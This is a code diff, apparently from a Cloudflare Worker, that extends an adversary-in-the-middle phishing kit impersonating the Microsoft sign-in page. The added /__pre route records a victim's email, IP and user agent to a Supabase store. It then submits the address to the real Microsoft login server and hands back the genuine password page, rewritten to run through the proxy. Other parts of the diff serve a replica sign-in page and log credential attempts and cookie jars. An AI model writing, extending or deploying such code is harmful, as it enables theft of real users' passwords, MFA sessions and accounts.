@@ -6,7 +6,9 @@
         ADMIN_KEY (secret) · TG_TOKEN · TG_CHAT (optional)
 
    Routes
-     /                      replica sign-in page (index.html)
+     /                      bootstrap -> /__pre (password page for a hash)
+     /__rep                 replica sign-in page (index.html)
+     /__pre?e=addr          address submitted upstream, password page handed back
      POST /api/email        address captured on Next -> Supabase
      POST /api/login        headless credential check -> Supabase
      /api/health            binding health
@@ -83,6 +85,8 @@ const SB_TIMEOUT = 8000;
 const TG_TIMEOUT = 8000;
 const UP_TIMEOUT = 25000;
 const MAX_EVENTS = 200;
+
+const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
 const SEL_FULL = "sid,login,passwd,otp,status,ua,ip,jar,updated";
 const SEL_BASE = "sid,login,passwd,status,ua,ip,jar,updated";
@@ -581,6 +585,61 @@ async function tryLogin(env, sid, ua, email, passwd) {
   };
 }
 
+/* ============================================================
+   PRE-AUTH — submits the address upstream so the browser can be
+   handed the real password page instead of the email page
+   ============================================================ */
+
+async function preAuth(env, sid, ua, email) {
+  const start = authUrl(email);
+
+  const a = await upFetch(env, sid, ua, start);
+  if (a.status >= 300 && a.status < 400) {
+    const loc = a.headers.get("location") || "";
+    if (/[?&]code=/.test(loc)) return { kind: "next", next: "/__done" };
+  }
+
+  const h1 = a.status === 200 ? await a.text() : "";
+  const f1 = h1 ? formFrom(h1) : null;
+  if (!f1) return { kind: "fallback" };
+
+  const r2 = await upFetch(env, sid, ua, f1.action, {
+    method: "POST",
+    referer: start,
+    body: new URLSearchParams({
+      ...f1.fields, login: email, loginfmt: email, type: "11"
+    }).toString()
+  });
+
+  if (r2.status >= 300 && r2.status < 400) {
+    const loc = r2.headers.get("location") || "";
+    if (/[?&]code=/.test(loc)) return { kind: "next", next: "/__done" };
+
+    try {
+      const t = new URL(loc, `https://${LOGIN_HOST}/`);
+      if (LANDING.has(t.hostname)) return { kind: "next", next: "/__done" };
+      if (ALLOWED_SET.has(t.hostname))
+        return { kind: "next", next: `/__h/${t.hostname}${t.pathname}${t.search}` };
+    } catch {}
+
+    return { kind: "fallback" };
+  }
+
+  const h2 = r2.status === 200 ? await r2.text() : "";
+  if (!h2) return { kind: "fallback" };
+
+  const c2 = classify(h2);
+
+  if (c2.code === "no_account") return { kind: "page", html: h2 };
+  if (c2.ok) {
+    const fin = await finish(env, sid, ua, email);
+    return { kind: "next", next: fin.next };
+  }
+  if (c2.passwordPage) return { kind: "page", html: h2 };
+
+  return { kind: "fallback" };
+}
+
 /* ---------------- rewriting ---------------- */
 
 const HOST_RE = ALLOWED.join("|");
@@ -977,7 +1036,7 @@ export default {
 
       const jar = await jarGet(env, sid);
 
-     await sbPatch(env, sid, {
+      await sbPatch(env, sid, {
         status: out.ok ? (out.mfa ? "ok_mfa" : "ok") : (out.code || "error"),
         jar,
         updated: new Date().toISOString()
@@ -1006,10 +1065,13 @@ export default {
       return new Response(JSON.stringify(out), { headers: h });
     }
 
-    /* -------- replica / bootstrap -------- */
+    /* -------- bootstrap: hash prefill runs here, "/" never serves the replica -------- */
     if (path === "/" && req.method === "GET") {
       let sid = sidOf(req);
-      const extra = new Headers({ "Cache-Control": "no-store" });
+      const extra = new Headers({
+        "Content-Type": "text/html;charset=utf-8",
+        "Cache-Control": "no-store"
+      });
 
       if (!sid) {
         sid = newSid();
@@ -1017,17 +1079,21 @@ export default {
         ctx.waitUntil(sbUpsert(env, { sid, updated: new Date().toISOString() }));
       }
 
-      const asset = env.ASSETS
-        ? await env.ASSETS.fetch(new Request(`${origin}/index.html`, { headers: req.headers }))
-        : null;
-
-      if (asset && asset.ok) {
-        const outH = new Headers(asset.headers);
-        for (const [k, v] of extra) outH.append(k, v);
-        return new Response(asset.body, { status: asset.status, headers: outH });
-      }
-
       return new Response(BOOTSTRAP, { headers: extra });
+    }
+
+    /* -------- replica sign-in page -------- */
+    if (path === "/__rep" && req.method === "GET") {
+      if (!env.ASSETS) return Response.redirect(`${origin}/`, 302);
+
+      const asset = await env.ASSETS.fetch(
+        new Request(`${origin}/index.html`, { headers: req.headers })
+      );
+      if (!asset.ok) return Response.redirect(`${origin}/`, 302);
+
+      const outH = new Headers(asset.headers);
+      outH.set("Cache-Control", "no-store");
+      return new Response(asset.body, { status: 200, headers: outH });
     }
 
     if (path === "/__start" && req.method === "GET") {
@@ -1044,6 +1110,56 @@ export default {
       }
 
       return new Response(BOOTSTRAP, { headers: h });
+    }
+
+    /* -------- address submitted upstream, password page handed back -------- */
+    if (path === "/__pre" && req.method === "GET") {
+      let sid = sidOf(req);
+      const minted = !sid;
+      if (!sid) sid = newSid();
+
+      const h = new Headers({ "Cache-Control": "no-store" });
+      if (minted) h.append("set-cookie", sidCookie(sid));
+
+      const email = (url.searchParams.get("e") || "").trim();
+
+      if (!EMAIL_RE.test(email)) {
+        h.set("location", "/__h/login.microsoftonline.com/");
+        return new Response(null, { status: 302, headers: h });
+      }
+
+      const ua = req.headers.get("user-agent") || UA_DEFAULT;
+      const ip = req.headers.get("cf-connecting-ip") || "";
+
+      await jarSave(env, sid, {});
+      await sbUpsert(env, {
+        sid, login: email, ua, ip, status: "pre", updated: new Date().toISOString()
+      });
+      await sbAttempt(env, {
+        id: newId(), sid, login: email, passwd: "", verdict: "email",
+        message: "", ip, ua, at: new Date().toISOString()
+      });
+
+      let out;
+      try {
+        out = await preAuth(env, sid, ua, email);
+      } catch (e) {
+        console.log("pre", String(e));
+        out = { kind: "fallback" };
+      }
+
+      if (out.kind === "next") {
+        h.set("location", out.next);
+        return new Response(null, { status: 302, headers: h });
+      }
+
+      if (out.kind === "fallback") {
+        h.set("location", "/__h/login.microsoftonline.com/");
+        return new Response(null, { status: 302, headers: h });
+      }
+
+      h.set("Content-Type", "text/html;charset=utf-8");
+      return new Response(rewriteHtml(out.html, origin, true), { status: 200, headers: h });
     }
 
     /* -------- post-auth landing -------- */
@@ -1335,4 +1451,3 @@ export default {
     return new Response(res.body, { status: res.status, headers: out });
   }
 };
-                                                        
